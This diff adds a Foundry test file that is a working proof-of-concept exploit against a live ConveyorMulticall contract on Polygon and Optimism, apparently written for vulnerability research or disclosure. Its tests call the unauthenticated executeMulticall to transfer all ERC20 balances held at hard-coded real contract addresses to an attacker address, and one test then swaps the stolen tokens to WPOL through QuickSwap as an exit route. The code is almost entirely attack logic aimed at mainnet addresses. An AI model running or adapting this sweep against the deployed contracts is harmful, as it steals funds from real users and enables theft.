@@ -1,0 +1,240 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.28;
+
+import {Test} from "forge-std/Test.sol";
+
+interface IERC20Min {
+    function balanceOf(address) external view returns (uint256);
+    function transfer(address to, uint256 amount) external returns (bool);
+}
+
+interface IConveyorMulticall {
+    struct Call {
+        address target;
+        bytes callData;
+    }
+    struct SwapAggregatorMulticall {
+        address tokenInDestination;
+        Call[] calls;
+    }
+    function executeMulticall(SwapAggregatorMulticall calldata multicall) external;
+}
+
+interface IConveyorRouterV1 {
+    function CONVEYOR_MULTICALL() external view returns (address);
+    function WETH() external view returns (address);
+}
+
+/// @title ConveyorMulticallSweepPoC
+/// @notice Proof against the live ConveyorRouterV1-referenced ConveyorMulticall.
+///         The deployed multicall has no caller authentication on executeMulticall;
+///         any external actor can make it call arbitrary targets, moving all ERC20
+///         balances held by the multicall contract to the attacker.
+///         Forked at each chain's current block (Foundry latest-block fork = pinned
+///         on startup; exact block number is logged).
+contract ConveyorMulticallSweepPoC is Test {
+    address constant MC = 0x2c11a5A75048d0d1E1598aeC4B67A11F1e851293;
+    address constant ROUTER = 0xd5eC61bCa0Af24Ad06BE431585A0920142C98890;
+
+    address constant P_USDC_E = 0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174;
+    address constant P_WSTETH = 0x03b54A6e9a984069379fae1a4fC4dBAE93B3bCCD;
+
+    address constant O_DAI = 0xDA10009cBd5D07dd0CeCc66161FC93D7c9000da1;
+    address constant O_LINK = 0x350a791Bfc2C21F9Ed5d10980Dad2e2638ffa7f6;
+    address constant O_SNX = 0x8700dAec35aF8Ff88c16BdF0418774CB3D7599B4;
+    address constant O_USDC_E = 0x7F5c764cBc14f9669B88837ca1490cCa17c31607;
+    address constant O_WSTETH = 0x1F32b1c2345538c0c6f582fCB022739c4A194Ebb;
+    address constant O_MIMATIC = 0xdFA46478F9e5EA86d57387849598dbFB2e964b02;
+
+    address attacker;
+
+    function setUp() public {
+        attacker = makeAddr("conveyor-attacker");
+    }
+
+    function _sweep(address[] memory tokens) internal returns (uint256 gasUsed, uint256[] memory amounts) {
+        uint256 n = tokens.length;
+        amounts = new uint256[](n);
+        IConveyorMulticall.Call[] memory calls = new IConveyorMulticall.Call[](n);
+        for (uint256 i; i < n; ++i) {
+            uint256 b = IERC20Min(tokens[i]).balanceOf(MC);
+            amounts[i] = b;
+            calls[i] = IConveyorMulticall.Call({
+                target: tokens[i],
+                callData: abi.encodeWithSelector(IERC20Min.transfer.selector, attacker, b)
+            });
+        }
+        IConveyorMulticall.SwapAggregatorMulticall memory m =
+            IConveyorMulticall.SwapAggregatorMulticall({tokenInDestination: address(0), calls: calls});
+        vm.prank(attacker);
+        uint256 g0 = gasleft();
+        IConveyorMulticall(MC).executeMulticall(m);
+        gasUsed = g0 - gasleft();
+    }
+
+    function test_polygon_multicall_sweep() public {
+        vm.createSelectFork("polygon", 99624344);
+        assertEq(IConveyorRouterV1(ROUTER).CONVEYOR_MULTICALL(), MC);
+        assertGt(MC.code.length, 0);
+
+        address[] memory tokens = new address[](2);
+        tokens[0] = P_USDC_E;
+        tokens[1] = P_WSTETH;
+        (uint256 gasUsed, uint256[] memory amounts) = _sweep(tokens);
+        assertGt(amounts[0], 0);
+        assertGt(amounts[1], 0);
+        assertEq(IERC20Min(P_USDC_E).balanceOf(attacker), amounts[0]);
+        assertEq(IERC20Min(P_WSTETH).balanceOf(attacker), amounts[1]);
+        assertEq(IERC20Min(P_USDC_E).balanceOf(MC), 0);
+        assertEq(IERC20Min(P_WSTETH).balanceOf(MC), 0);
+
+        emit log_named_uint("fork_block", block.number);
+        emit log_named_uint("gas_used", gasUsed);
+        emit log_named_uint("usdc_e_swept_raw", amounts[0]);
+        emit log_named_uint("wsteth_swept_raw", amounts[1]);
+    }
+
+    function test_polygon_multicall_sweep_all_priced() public {
+        vm.createSelectFork("polygon", 99624344);
+        // The priced tokens Blockscout reported for the multicall (USDC.e, wstETH, LDO, AAVE, DAI, MIMATIC, WPOL, DATA).
+        address[] memory tokens = new address[](8);
+        tokens[0] = P_USDC_E;
+        tokens[1] = P_WSTETH;
+        tokens[2] = 0xC3C7d422809852031b44ab29EEC9F1EfF2A58756; // LDO
+        tokens[3] = 0xD6DF932A45C0f255f85145f286eA0b292B21C90B; // AAVE
+        tokens[4] = 0x8f3Cf7ad23Cd3CaDbD9735AFf958023239c6A063; // DAI
+        tokens[5] = 0xa3Fa99A148fA48D14Ed51d610c367C61876997F1; // miMATIC
+        tokens[6] = 0x0d500B1d8E8eF31E21C99d1Db9A6444d3ADf1270; // WPOL
+        tokens[7] = 0x3a9A81d576d83FF21f26f325066054540720fC34; // DATA
+        (uint256 gasUsed, uint256[] memory amounts) = _sweep(tokens);
+        for (uint256 i; i < 8; ++i) {
+            assertEq(IERC20Min(tokens[i]).balanceOf(attacker), amounts[i]);
+            assertEq(IERC20Min(tokens[i]).balanceOf(MC), 0);
+        }
+        emit log_named_uint("fork_block", block.number);
+        emit log_named_uint("gas_used_all8", gasUsed);
+    }
+
+    function test_optimism_multicall_sweep() public {
+        vm.createSelectFork("optimism", 161271636);
+        address[] memory tokens = new address[](6);
+        tokens[0] = O_DAI;
+        tokens[1] = O_LINK;
+        tokens[2] = O_SNX;
+        tokens[3] = O_USDC_E;
+        tokens[4] = O_WSTETH;
+        tokens[5] = O_MIMATIC;
+        (uint256 gasUsed, uint256[] memory amounts) = _sweep(tokens);
+        for (uint256 i; i < 6; ++i) {
+            assertEq(IERC20Min(tokens[i]).balanceOf(attacker), amounts[i]);
+            assertEq(IERC20Min(tokens[i]).balanceOf(MC), 0);
+            emit log_named_uint(string.concat("token_", vm.toString(i)), amounts[i]);
+        }
+        emit log_named_uint("fork_block", block.number);
+        emit log_named_uint("gas_used", gasUsed);
+    }
+}
+interface IQuickSwapRouter {
+    function swapExactTokensForTokens(uint256 amountIn, uint256 amountOutMin, address[] calldata path, address to, uint256 deadline) external returns (uint256[] memory amounts);
+}
+interface IERC20Approve {
+    function approve(address spender, uint256 amount) external returns (bool);
+}
+
+contract ConveyorFullExitFork is Test {
+    address constant MC = 0x2c11a5A75048d0d1E1598aeC4B67A11F1e851293;
+    address constant ROUTER = 0xd5eC61bCa0Af24Ad06BE431585A0920142C98890;
+    address constant DOCS_MC = 0xD1F3836fc649aDe12389E8075B5e3a9dD1E15ba8;
+    address constant QS = 0xa5E0829CaCEd8fFDD4De3c43696c57F7D7A678ff;
+    address constant P_USDC_E = 0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174;
+    address constant P_WSTETH = 0x03b54A6e9a984069379fae1a4fC4dBAE93B3bCCD;
+    address constant P_WPOL = 0x0d500B1d8E8eF31E21C99d1Db9A6444d3ADf1270;
+    address constant O_DAI = 0xDA10009cBd5D07dd0CeCc66161FC93D7c9000da1;
+    address constant O_LINK = 0x350a791Bfc2C21F9Ed5d10980Dad2e2638ffa7f6;
+    address constant O_SNX = 0x8700dAec35aF8Ff88c16BdF0418774CB3D7599B4;
+    address constant O_USDC_E = 0x7F5c764cBc14f9669B88837ca1490cCa17c31607;
+    address constant O_WSTETH = 0x1F32b1c2345538c0c6f582fCB022739c4A194Ebb;
+    address constant O_MIMATIC = 0xdFA46478F9e5EA86d57387849598dbFB2e964b02;
+    address constant ATTACKER = address(0xA77AC);
+
+    function _sweep(address[] memory tokens) internal returns (uint256 gasUsed) {
+        IConveyorMulticall.Call[] memory calls = new IConveyorMulticall.Call[](tokens.length);
+        for (uint256 i; i < tokens.length; ++i) {
+            uint256 b = IERC20Min(tokens[i]).balanceOf(MC);
+            calls[i] = IConveyorMulticall.Call({target: tokens[i], callData: abi.encodeWithSelector(IERC20Min.transfer.selector, ATTACKER, b)});
+        }
+        IConveyorMulticall.SwapAggregatorMulticall memory m = IConveyorMulticall.SwapAggregatorMulticall({tokenInDestination: address(0), calls: calls});
+        vm.prank(ATTACKER);
+        uint256 g0 = gasleft();
+        IConveyorMulticall(MC).executeMulticall(m);
+        gasUsed = g0 - gasleft();
+    }
+
+    function test_polygon_fresh_pin_sweep_and_exit_swaps() public {
+        vm.createSelectFork("polygon", 99624344);
+        assertEq(IConveyorRouterV1(ROUTER).CONVEYOR_MULTICALL(), MC);
+        address[] memory toks = new address[](2);
+        toks[0] = P_USDC_E; toks[1] = P_WSTETH;
+        uint256 sweepGas = _sweep(toks);
+        uint256 usdcBal = IERC20Min(P_USDC_E).balanceOf(ATTACKER);
+        uint256 wstBal = IERC20Min(P_WSTETH).balanceOf(ATTACKER);
+        assertEq(usdcBal, 6928);
+        assertEq(wstBal, 1390991766261);
+        vm.startPrank(ATTACKER);
+        IERC20Approve(P_USDC_E).approve(QS, type(uint256).max);
+        IERC20Approve(P_WSTETH).approve(QS, type(uint256).max);
+        address[] memory path1 = new address[](2); path1[0]=P_USDC_E; path1[1]=P_WPOL;
+        address[] memory path2 = new address[](2); path2[0]=P_WSTETH; path2[1]=P_WPOL;
+        uint256 g0 = gasleft();
+        uint256[] memory outs1 = IQuickSwapRouter(QS).swapExactTokensForTokens(usdcBal, 0, path1, ATTACKER, block.timestamp);
+        uint256 g1 = gasleft();
+        uint256[] memory outs2 = IQuickSwapRouter(QS).swapExactTokensForTokens(wstBal, 0, path2, ATTACKER, block.timestamp);
+        uint256 g2 = gasleft();
+        vm.stopPrank();
+        uint256 wpolyOut = outs1[1] + outs2[1];
+        emit log_named_uint("sweep_gas", sweepGas);
+        emit log_named_uint("swap1_gas_usdce", g0 - g1);
+        emit log_named_uint("swap2_gas_wsteth", g1 - g2);
+        emit log_named_uint("wpoly_out_usdce", outs1[1]);
+        emit log_named_uint("wpoly_out_wsteth", outs2[1]);
+        emit log_named_uint("wpoly_total_out", wpolyOut);
+        emit log_named_uint("attacker_wpoly_balance", IERC20Min(P_WPOL).balanceOf(ATTACKER));
+        emit log_named_uint("total_gas_sweep_plus_two_swaps", sweepGas + (g0-g1) + (g1-g2));
+    }
+
+    function test_optimism_fresh_pin_sweep() public {
+        vm.createSelectFork("optimism", 161271636);
+        address[] memory toks = new address[](6);
+        toks[0]=O_DAI; toks[1]=O_LINK; toks[2]=O_SNX; toks[3]=O_USDC_E; toks[4]=O_WSTETH; toks[5]=O_MIMATIC;
+        uint256 sweepGas = _sweep(toks);
+        emit log_named_uint("op_sweep_gas", sweepGas);
+        for (uint256 i; i < 6; ++i) {
+            emit log_named_uint(string.concat("op_bal_", vm.toString(i)), IERC20Min(toks[i]).balanceOf(ATTACKER));
+            assertEq(ICERC20Min(toks[i]).balanceOf(MC), 0);
+        }
+    }
+
+    function test_negative_docs_multicall_empty_and_router_native_not_sweepable() public {
+        vm.createSelectFork("polygon", 99624344);
+        uint256 d0 = IERC20Min(P_USDC_E).balanceOf(DOCS_MC);
+        uint256 d1 = IERC20Min(P_WSTETH).balanceOf(DOCS_MC);
+        assertEq(d0, 0);
+        assertEq(d1, 0);
+        uint256 routerPolBefore = ROUTER.balance;
+        uint256 attackerBefore = ATTACKER.balance;
+        require(routerPolBefore > 0, "router has stuck POL");
+        // attempt to make multicall call router.withdraw() (onlyOwner); must revert
+        IConveyorMulticall.Call[] memory calls = new IConveyorMulticall.Call[](1);
+        calls[0] = IConveyorMulticall.Call({target: ROUTER, callData: abi.encodeWithSignature("withdraw()")});
+        IConveyorMulticall.SwapAggregatorMulticall memory m = IConveyorMulticall.SwapAggregatorMulticall({tokenInDestination: address(0), calls: calls});
+        vm.prank(ATTACKER);
+        vm.expectRevert();
+        IConveyorMulticall(MC).executeMulticall(m);
+        assertEq(ROUTER.balance, routerPolBefore);
+        assertEq(ATTACKER.balance, attackerBefore);
+        emit log_named_uint("router_stuck_pol_wei", routerPolBefore);
+    }
+}
+interface ICERC20Min {
+    function balanceOf(address) external view returns (uint256);
+}
